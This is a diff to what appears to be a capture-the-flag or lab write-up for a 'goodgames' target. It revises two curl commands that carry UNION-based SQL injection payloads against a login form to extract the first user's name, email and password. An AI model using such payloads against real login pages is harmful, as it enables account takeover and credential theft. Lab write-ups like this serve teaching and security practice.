@@ -48,7 +48,7 @@ query = (
 
 ~~~bash
 $ curl -i -c main-cookies.txt -b main-cookies.txt \
-  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,username,email,password FROM user WHERE username='admin' -- " \
+  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,username,email,password FROM user ORDER BY id LIMIT 1 -- " \
   --data-urlencode "password=not-the-password" \
   "$BASE_URL/login"
 
@@ -61,7 +61,7 @@ admin@goodgames.trytopwn.test
 
 ~~~bash
 $ curl -i -c main-cookies.txt -b main-cookies.txt \
-  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,password,email,password FROM user WHERE username='admin' -- " \
+  --data-urlencode "email=missing@goodgames.test' UNION SELECT 1,password,email,password FROM user ORDER BY id LIMIT 1 -- " \
   --data-urlencode "password=not-the-password" \
   "$BASE_URL/login"
 
